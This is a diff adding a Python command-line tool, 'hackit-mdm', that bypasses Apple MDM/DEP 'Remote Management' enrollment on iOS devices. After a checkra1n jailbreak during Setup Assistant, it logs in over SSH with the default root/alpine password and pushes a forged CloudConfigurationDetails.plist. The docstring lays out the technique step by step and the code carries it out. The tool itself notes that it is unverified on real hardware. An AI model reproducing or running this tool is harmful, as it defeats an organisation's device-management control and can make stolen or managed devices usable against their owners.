@@ -1,0 +1,157 @@
+#!/usr/bin/env python3
+"""
+hackit-mdm -- MDM (Mobile Device Management) enrollment bypass.
+
+Distinct from iCloud Activation Lock (bin/hackit's `bypass` command):
+MDM enrollment is a separate check Setup Assistant performs against
+Apple's DEP/ABM (Device Enrollment Program / Apple Business Manager)
+servers, keyed on the device's serial number. If the org that enrolled
+it still has it registered there, Setup Assistant is forced into a
+mandatory "Remote Management" screen. This is NOT SEP-sealed like
+Activation Lock is -- it's a local Setup Assistant state check, so a
+jailbreak-based file write during Setup Assistant defeats it, even on
+chips where iCloud bypass is a dead end (see 26.3-vulnerability.md).
+
+Technique (cross-verified against two independent public writeups,
+2026-09-04):
+  1. Jailbreak via checkra1n (hacktivation.sh Option 3, or
+     Legacy-iOS-Kit) WHILE STILL in Setup Assistant -- before it
+     reaches the DEP/MDM check / "Remote Management" screen.
+  2. SSH in with checkra1n's default root/alpine (same access pattern
+     as bypass_scripts/mobileactivationd_*/run.sh), and write a plist
+     to:
+       /private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/CloudConfigurationDetails.plist
+     marking ConfigurationWasApplied / CloudConfigurationUIComplete /
+     PostSetupProfileWasInstalled all true.
+  3. Setup Assistant reads this state as "MDM enrollment already
+     completed" and proceeds to the Home Screen instead of enrolling.
+
+Sources:
+  https://gist.github.com/FrankSpierings/a5f6c0b8ae640bfa9909a396e1ceb03c
+    (this tool's approach -- the targeted plist-key technique above)
+  https://github.com/R3verseG0d/MDM-Bypass
+    (independently corroborates the checkra1n/SSH access chain;
+    describes a cruder rm -rf + reinstall-a-blocking-profile variant
+    via macOS-only Apple Configurator instead -- not used here)
+
+NOT independently verified against real hardware by this repo. The
+plist content here reflects only the keys the source documents; the
+real file may have additional fields Setup Assistant checks on some
+iOS versions. If it doesn't work on a given device/iOS combo, that's
+useful to know -- please report back with what actually happened.
+
+Subcommands:
+  check     Report jailbreak/SSH reachability and next steps
+  bypass    Push the bypass plist over SSH (device must already be
+            jailbroken via checkra1n and still in Setup Assistant)
+"""
+import argparse, plistlib, subprocess, sys, tempfile, time
+from pathlib import Path
+
+PLIST_TARGET_DIR = ("/private/var/containers/Shared/SystemGroup/"
+                     "systemgroup.com.apple.configurationprofiles/Library/"
+                     "ConfigurationProfiles")
+PLIST_NAME = "CloudConfigurationDetails.plist"
+
+
+def sh_out(*a, timeout=10):
+    r = subprocess.run(list(a), capture_output=True, text=True, timeout=timeout)
+    return r.returncode, r.stdout, r.stderr
+
+
+def find_jailbreak_ssh_port():
+    """Same probe pattern as bin/hackit's is_jailbroken_ssh_reachable."""
+    for port in ("22", "44"):
+        subprocess.run(["pkill", "-f", "iproxy 2222"],
+                       stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        proc = subprocess.Popen(["iproxy", "2222", port],
+                                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        time.sleep(2)
+        rc, _, _ = sh_out("sshpass", "-p", "alpine", "ssh",
+                          "-o", "StrictHostKeyChecking=no",
+                          "-o", "ConnectTimeout=4",
+                          "-p", "2222", "root@localhost", "true", timeout=8)
+        proc.terminate()
+        if rc == 0:
+            return port
+    return None
+
+
+def cmd_check(args):
+    print("[*] MDM bypass prerequisites:")
+    print("    Device must be jailbroken via checkra1n WHILE STILL in Setup")
+    print("    Assistant -- before it reaches the 'Remote Management' screen.")
+    print("    (hacktivation.sh Option 3, or Legacy-iOS-Kit's checkra1n path)")
+    print("[*] Checking for jailbreak SSH access...")
+    port = find_jailbreak_ssh_port()
+    if port:
+        print(f"[+] Jailbroken, SSH reachable on port {port}.")
+        print("[+] Run: hackit-mdm bypass")
+    else:
+        print("[-] Not reachable. Jailbreak the device first (still in Setup")
+        print("    Assistant, not yet past the Remote Management screen), then retry.")
+
+
+def cmd_bypass(args):
+    port = find_jailbreak_ssh_port()
+    if not port:
+        print("[-] Device not reachable via jailbreak SSH. Run 'hackit-mdm check' first.")
+        sys.exit(1)
+
+    plist_data = {
+        "ConfigurationWasApplied": True,
+        "CloudConfigurationUIComplete": True,
+        "PostSetupProfileWasInstalled": True,
+    }
+    with tempfile.NamedTemporaryFile(suffix=".plist", delete=False) as f:
+        plistlib.dump(plist_data, f)
+        local_path = f.name
+
+    subprocess.run(["pkill", "-f", "iproxy 2222"],
+                   stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    proc = subprocess.Popen(["iproxy", "2222", port],
+                            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    time.sleep(2)
+    try:
+        remote_path = f"{PLIST_TARGET_DIR}/{PLIST_NAME}"
+
+        print("[*] Ensuring target directory exists on device...")
+        rc, _, err = sh_out("sshpass", "-p", "alpine", "ssh",
+            "-o", "StrictHostKeyChecking=no", "-p", "2222", "root@localhost",
+            f"mkdir -p '{PLIST_TARGET_DIR}'", timeout=10)
+        if rc != 0:
+            print(f"[-] Failed to create target directory: {err.strip()}")
+            sys.exit(1)
+
+        print(f"[*] Pushing {PLIST_NAME}...")
+        rc, _, err = sh_out("sshpass", "-p", "alpine", "scp",
+            "-o", "StrictHostKeyChecking=no", "-P", "2222",
+            local_path, f"root@localhost:{remote_path}", timeout=15)
+        if rc != 0:
+            print(f"[-] scp failed: {err.strip()}")
+            sys.exit(1)
+
+        sh_out("sshpass", "-p", "alpine", "ssh",
+            "-o", "StrictHostKeyChecking=no", "-p", "2222", "root@localhost",
+            f"chmod 644 '{remote_path}'", timeout=10)
+
+        print("[+] Plist pushed. Continue through Setup Assistant on the device --")
+        print("    it should skip the Remote Management / MDM enrollment screen.")
+        print("[*] Not independently verified on real hardware -- if the Remote")
+        print("    Management screen still appears, please report back.")
+    finally:
+        proc.terminate()
+        Path(local_path).unlink(missing_ok=True)
+
+
+def main():
+    ap = argparse.ArgumentParser(prog="hackit-mdm")
+    sub = ap.add_subparsers(dest="cmd", required=True)
+    sub.add_parser("check").set_defaults(fn=cmd_check)
+    sub.add_parser("bypass").set_defaults(fn=cmd_bypass)
+    args = ap.parse_args()
+    args.fn(args)
+
+
+if __name__ == "__main__":
+    main()
